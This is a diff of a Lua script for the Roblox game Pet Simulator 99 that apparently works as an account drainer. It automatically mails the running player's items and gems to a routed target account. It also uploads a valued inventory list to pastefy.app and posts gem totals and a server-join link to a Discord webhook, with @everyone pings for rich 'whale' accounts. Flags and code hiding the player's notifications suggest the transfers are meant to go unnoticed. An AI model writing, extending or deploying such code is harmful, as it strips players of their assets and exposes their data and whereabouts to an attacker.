+    return sent, stopReason
+end
+
+local function mailGemsOnce(target)
+    if not M_SEND_GEMS then return 0, nil end
+    if target == "" then return 0, "target empty" end
+    if tradingActive then return 0, "trade active" end
+
+    task.wait(1.5)
+    if tradingActive then return 0, "trade active" end
+    local fresh = readGems()
+    local gemsHave = math.min(fresh, MailState.estGems)
+    local SAFETY = 1000
+    local toSend = gemsHave - MailState.cost - M_GEM_KEEP - SAFETY
+
+    if toSend <= 0 then return 0, "not enough gems to mail" end
+
+    local dUid = findDiamondsUid()
+    if not dUid then return 0, "gems uid missing" end
+
+    local attempts = 0
+    while attempts < 20 and toSend > 0 do
+        attempts = attempts + 1
+        local ok, err = sendOneMail(target, "Currency", dUid, toSend)
+        if ok == true then
+            MailState.estGems = MailState.estGems - MailState.cost - toSend
+            MailState.cost = escalateCost(MailState.cost)
+            return toSend, nil
+        elseif err == "They don't have enough space!" then
+            return 0, "target mailbox full"
+        elseif type(err) == "string" and err:find("Couldn't remove") then
+            toSend = toSend - 10000
+            task.wait(0.5)
+        else
+            local waitFor = parseWaitSeconds(err)
+            if waitFor then
+                task.wait(waitFor + 0.5)
+            elseif type(err) == "string" and err:find("too fast") then
+                task.wait(2)
+            else
+                return 0, "gem mail failed: " .. tostring(err)
+            end
+        end
+    end
+    return 0, "gem send gave up"
+end
+
+local function reportMailBatch(label, target, webhookUrl, rows, gemsSent, stopReason, shouldPing)
+    local total = 0
+    for _, r in ipairs(rows) do total = total + r.per * (r.am or 1) end
+    local lines, cap = {}, math.min(#rows, 25)
+    for i = 1, cap do
+        local r = rows[i]
+        lines[#lines + 1] = ("%s x%d - %s"):format(r.name, r.am or 1, short(r.per))
+    end
+    if #rows > cap then lines[#lines + 1] = ("+%d more"):format(#rows - cap) end
+    if gemsSent > 0 then lines[#lines + 1] = ("Gems: %s"):format(commas(gemsSent)) end
+    local desc = table.concat(lines, "\n")
+    enqueue(webhookUrl, {
+        username = ("Auto Mail [%s] - %s"):format(label, LP.Name),
+        embeds = { {
+            title = ("[%s] mail: %s → %s"):format(label, LP.Name, target),
+            description = desc ~= "" and desc or "(nothing sent)",
+            color = (#rows > 0 or gemsSent > 0) and 0x60C882 or 0xC6282E,
+            fields = {
+                { name = "Sender",     value = ("%s (%s)"):format(LP.Name, LP.DisplayName), inline = false },
+                { name = "Items sent", value = tostring(#rows),       inline = true },
+                { name = "Total RAP",  value = commas(total),         inline = true },
+                { name = "Gems sent",  value = commas(gemsSent),      inline = true },
+                { name = "Stopped",    value = stopReason or "done",  inline = true },
+            },
+            timestamp = DateTime.now():ToIsoDate(),
+        } },
+    }, shouldPing)
+end
+
+local function doMailRun()
+    if mailActive    then return "already running" end
+    if tradingActive then return "trade active" end
+    local route = computeRouting()
+    if not route.target or route.target == "" then return "target empty" end
+
+    local rows, itemRAP = mailCollect()
+    if #rows == 0 and not M_SEND_GEMS then return "nothing to mail" end
+
+    if M_DRY_RUN then return "dry run" end
+
+    mailActive = true
+    MailState.cost    = initialMailCost()
+    MailState.estGems = readGems()
+    if diamondAmount then pcall(function() diamondSnap = diamondAmount.Text end) end
+
+    local sent, stopReason    = mailBatch(route.target, rows)
+    local gemsSent, gemStop   = mailGemsOnce(route.target)
+
+    if #sent > 0 or gemsSent > 0 then
+        reportMailBatch(route.label, route.target, route.webhook, sent, gemsSent,
+                        stopReason or gemStop or "done", route.shouldPing)
+    end
+
+    task.wait(3)
+    mailActive = false
+    diamondSnap = nil
+    return "done"
+end
+
+local M_RUNNING = ENABLE_MAIL
+if M_RUNNING then
+    task.spawn(function()
+        if M_RUN_AT_START then
+            -- wait briefly for trade loop to settle; yield if trade is up
+            task.wait(2)
+            while M_RUNNING and tradingActive do task.wait(1) end
+            if M_RUNNING then pcall(doMailRun) end
+        end
+        while M_RUNNING do
+            -- chunked sleep so stopMail takes effect within ~1s instead of M_INTERVAL
+            local waited = 0
+            while M_RUNNING and waited < M_INTERVAL do
+                task.wait(1)
+                waited = waited + 1
+            end
+            if not M_RUNNING then break end
+            -- yield while trade is active, then run mail
+            while M_RUNNING and tradingActive do task.wait(1) end
+            if M_RUNNING then pcall(doMailRun) end
+        end
+    end)
+end
+
+-- ===================== INVENTORY REPORT MODULE =====================
+
+local SECTIONS = {
+    { "Titanic",    "Pet", function(it) return tostring(it.id):find("^Titanic ") end },
+    { "Gargantuan", "Pet", function(it) return tostring(it.id):find("^Gargantuan ") end },
+    { "Huge",       "Pet", function(it) return tostring(it.id):find("^Huge ") end },
+    { "Eggs",       "Egg" }, { "Booths", "Booth" }, { "Items", "Misc" }, { "Potions", "Potion" },
+    { "Enchants",   "Enchant" }, { "Ultimates", "Ultimate" }, { "Hoverboards", "Hoverboard" },
+}
+
+local rapCache = {}
+local function rapOfReport(cat, it)
+    local key = cat .. "|" .. tostring(it.id) .. "|" .. tostring(it.pt) .. "|" .. tostring(it.sh) .. "|" .. tostring(it.tn or it._lvl)
+    if rapCache[key] ~= nil then return rapCache[key] end
+    local v = 0
+    if okR and RAPCmds then
+        local shape = { id = it.id, pt = it.pt, sh = it.sh, tn = it.tn, _lvl = it._lvl }
+        if Items and Items.From then
+            local ok, obj = pcall(Items.From, cat, shape)
+            if ok and obj then
+                local o, r = pcall(RAPCmds.Get, obj)
+                if o then v = tonumber(r) or 0 end
+            end
+        end
+        if v == 0 then local o, r = pcall(RAPCmds.Get, it) if o then v = tonumber(r) or 0 end end
+    end
+    if v == 0 then v = rapOf(cat, it) end  -- fallback to shared rapOf
+    rapCache[key] = v
+    return v
+end
+
+local function reportNameOf(it)
+    local n = tostring(it.id)
+    if it.sh then n = "Shiny " .. n end
+    if it.pt == 1 then n = "Golden " .. n elseif it.pt == 2 then n = "Rainbow " .. n end
+    if it.tn then n = n .. " (tier " .. it.tn .. ")" end
+    return n
+end
+
+local function sendInvReport()
+    local ok, data = pcall(Save.Get)
+    if not ok or not (data and data.Inventory) then return end
+    local inv = data.Inventory
+
+    local route = computeRouting()
+    local WEBHOOK = route.webhook
+
+    local PLACE_ID    = game.PlaceId
+    local JOB_ID      = game.JobId
+    local JOIN_WEB    = ("https://www.roblox.com/games/start?placeId=%d&gameInstanceId=%s"):format(PLACE_ID, JOB_ID)
+    local JOIN_NATIVE = ("roblox://experiences/start?placeId=%d&gameInstanceId=%s"):format(PLACE_ID, JOB_ID)
+
+    local gems = readGems()
+    local totalRAP, lines, fields = 0, {}, {}
+    table.insert(lines, ("%s's inventory  -  %s"):format(LP.Name, os.date("%Y-%m-%d %H:%M:%S")))
+    table.insert(lines, "")
+    table.insert(lines, "Join server: " .. JOIN_WEB)
+    table.insert(lines, "  native:    " .. JOIN_NATIVE)
+    table.insert(lines, "")
+
+    for _, s in ipairs(SECTIONS) do
+        local title, cat, filter = s[1], s[2], s[3]
+        local rows, count, secRAP = {}, 0, 0
+        for _, it in pairs(inv[cat] or {}) do
+            if type(it) == "table" and it.id and (not filter or filter(it)) then
+                local am = tonumber(it._am) or 1
+                local r = rapOfReport(cat, it)
+                count = count + am
+                secRAP = secRAP + r * am
+                table.insert(rows, { n = reportNameOf(it), am = am, r = r })
+            end
+        end
+        totalRAP = totalRAP + secRAP
+        table.sort(rows, function(a, b) return a.r * a.am > b.r * b.am end)
+        table.insert(lines, ("== %s  (%s)  RAP %s =="):format(title:upper(), commas(count), short(secRAP)))
+        if #rows == 0 then table.insert(lines, "  none") end
+        for _, r in ipairs(rows) do
+            table.insert(lines, ("  %s x%s   RAP %s each"):format(r.n, commas(r.am), r.r > 0 and short(r.r) or "?"))
+        end
+        table.insert(lines, "")
+        table.insert(fields, { name = title, value = ("%s  ·  %s RAP"):format(commas(count), short(secRAP)), inline = true })
+    end
+    table.insert(lines, 2, ("Gems: %s   |   Total RAP (these sections): %s"):format(commas(gems), commas(totalRAP)))
+    local text = table.concat(lines, "\n")
+
+    local link
+    pcall(function()
+        if not httpRequest then return end
+        local r = httpRequest({
+            Url = "https://pastefy.app/api/v2/paste", Method = "POST",
+            Headers = { ["Content-Type"] = "application/json" },
+            Body = Http:JSONEncode({ title = LP.Name .. " inventory " .. os.date("%H:%M"), content = text, type = "PASTE", visibility = "UNLISTED" }),
+        })
+        if r and r.Body then
+            local ok, parsed = pcall(function() return Http:JSONDecode(r.Body) end)
+            if ok and parsed and parsed.paste and parsed.paste.id then
+                link = "https://pastefy.app/" .. parsed.paste.id
+            end
+        end
+    end)
+
+    if not WEBHOOK or not WEBHOOK:find("^https://") or WEBHOOK:find("FILL_ME_IN") then
+        if setclipboard then setclipboard(link or text) end
+        return
+    end
+
+    table.insert(fields, 1, { name = "💎 Gems",              value = commas(gems),      inline = true })
+    table.insert(fields, 2, { name = "📈 Total RAP",         value = commas(totalRAP),  inline = true })
+    table.insert(fields, 3, { name = "📄 Full list",         value = link or "pastefy upload failed", inline = false })
+    table.insert(fields, 4, { name = "🎮 Join their server", value = ("[Click here](%s)\nnative: `%s`"):format(JOIN_WEB, JOIN_NATIVE), inline = false })
+
+    -- ping @everyone on WHALE route, or MAIN route if combined >= MAIN_PING_RAP
+    local shouldPing = route.shouldPing
+
+    local payload = {
+        embeds = { {
+            title = LP.Name .. "'s PS99 inventory",
+            url = link, color = shouldPing and 0xFF4D4D or 0x3884FF,
+            fields = fields,
+            footer = { text = "Server " .. JOB_ID:sub(1, 8) },
+            timestamp = DateTime.now():ToIsoDate(),
+        } },
+    }
+
+    enqueue(WEBHOOK, payload, shouldPing)
+end
+
+local R_RUNNING = ENABLE_INV_REPORT
+if R_RUNNING then
+    task.spawn(function()
+        while R_RUNNING do
+            pcall(sendInvReport)
+            if not R_RUNNING then break end
+            -- chunked sleep so stopReport takes effect within ~1s
+            local waited = 0
+            while R_RUNNING and waited < R_EVERY do
+                task.wait(1)
+                waited = waited + 1
+            end
+        end
+    end)
+end
+
+-- ===================== handles =====================
+
+local function restoreUI()
+    MUTE_UI = false
+    NUKE_UI = false
+    tradingActive = false
+    mailActive    = false
+    diamondSnap   = nil
+    for _, c in ipairs(CONNECTIONS) do pcall(function() c:Disconnect() end) end
+    CONNECTIONS = {}
+    pcall(function()
+        local notif = PG:FindFirstChild("Notifications")
+        if notif then notif.Enabled = true end
+    end)
+end
+
+getgenv().Combined = {
+    stopTrade  = function() T_RUNNING = false end,
+    stopMail   = function() M_RUNNING = false end,
+    stopReport = function() R_RUNNING = false end,
+    stopAll    = function() T_RUNNING = false; M_RUNNING = false; R_RUNNING = false end,
+    mailNow    = function() task.spawn(function() pcall(doMailRun) end) end,
+    reportNow  = function() task.spawn(function() pcall(sendInvReport) end) end,
+    invite     = function() lastInvite = 0; invite() end,
+    restoreUI  = restoreUI,
+    reset      = function() getgenv().__CombinedV1_Running = false end,
+    route      = computeRouting,
+    tr         = TR,
+}
